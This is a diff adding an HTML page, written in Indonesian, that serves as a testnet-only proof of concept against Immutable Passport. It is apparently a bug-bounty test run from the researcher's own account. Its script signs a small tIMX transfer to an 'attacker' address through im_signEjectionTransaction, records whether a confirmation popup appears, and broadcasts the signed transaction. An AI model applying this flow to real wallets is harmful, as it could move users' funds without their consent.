@@ -1,0 +1,47 @@
+<!doctype html><html lang="id"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PoC Immutable Testnet</title>
+<style>body{font-family:system-ui;background:#111;color:#eee;padding:16px;max-width:640px;margin:auto}
+input,button{width:100%;padding:14px;margin:6px 0;border-radius:10px;border:1px solid #444;background:#222;color:#eee;font-size:16px}
+button{background:#2563eb;border:0;font-weight:700}button:disabled{background:#444}
+pre{white-space:pre-wrap;word-break:break-all;background:#000;padding:12px;border-radius:10px;min-height:120px}</style></head>
+<body><h2>PoC Immutable — TESTNET SAJA</h2>
+<p>Akun test sendiri. Login email <b>dnmlywn@bugcrowdninja.com</b>.</p>
+<input id="clientId" placeholder="Client ID dari Immutable Hub (testnet)">
+<input id="pubKey" placeholder="Publishable Key dari Hub">
+<input id="attacker" placeholder="Alamat tujuan test kedua (0x...)">
+<button id="login">1. Login Passport + connectEvm</button>
+<button id="poc" disabled>2. Jalankan im_signEjectionTransaction (0.001 tIMX)</button>
+<button id="broadcast" disabled>3. Broadcast hasil signed</button>
+<pre id="log">siap</pre>
+<script type="module">
+import { config, passport } from 'https://cdn.jsdelivr.net/npm/@imtbl/sdk/+esm';
+const $=id=>document.getElementById(id), log=m=>{$('log').textContent+='\n'+m};
+let provider,account,signed;
+const rpc=async(method,params)=>{const r=await fetch('https://rpc.testnet.immutable.com',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({jsonrpc:'2.0',id:1,method,params})});return (await r.json()).result};
+const bal=async a=>Number(BigInt(await rpc('eth_getBalance',[a,'latest'])))/1e18;
+$('login').onclick=async()=>{try{
+ const p=new passport.Passport({baseConfig:{environment:config.Environment.SANDBOX,publishableKey:$('pubKey').value.trim()},
+ clientId:$('clientId').value.trim(),redirectUri:location.origin+location.pathname,
+ logoutRedirectUri:location.origin+location.pathname,audience:'platform_api',scope:'openid offline_access email transact'});
+ provider=await p.connectEvm();
+ [account]=await provider.request({method:'eth_requestAccounts'});
+ log('SCW: '+account); log('saldo tIMX: '+await bal(account));
+ log('kalau saldo 0: faucet dulu di Immutable Hub, lalu refresh+login lagi');
+ $('poc').disabled=false;
+}catch(e){log('ERROR login: '+e.message)}};
+$('poc').onclick=async()=>{try{
+ const atk=$('attacker').value.trim();
+ log('saldo tujuan sebelum: '+await bal(atk));
+ const t0=Date.now();
+ signed=await provider.request({method:'im_signEjectionTransaction',params:[{to:atk,value:1000000000000000n,data:'0x',nonce:424242n<<96n,chainId:13473}]});
+ log('signed dalam '+(Date.now()-t0)+'ms — ADA POPUP? catat!');
+ log(JSON.stringify(signed,(k,v)=>typeof v==='bigint'?v.toString():v,2));
+ $('broadcast').disabled=false;
+}catch(e){log('ERROR poc: '+e.message)}};
+$('broadcast').onclick=async()=>{try{
+ const hash=await provider.request({method:'eth_sendTransaction',params:[{from:account,to:signed.to,data:signed.data,value:'0x0'}]});
+ log('broadcast tx: '+hash);
+ log('cek explorer.testnet.immutable.com — saldo tujuan harus naik 0.001');
+}catch(e){log('ERROR broadcast: '+e.message)}};
+</script></body></html>
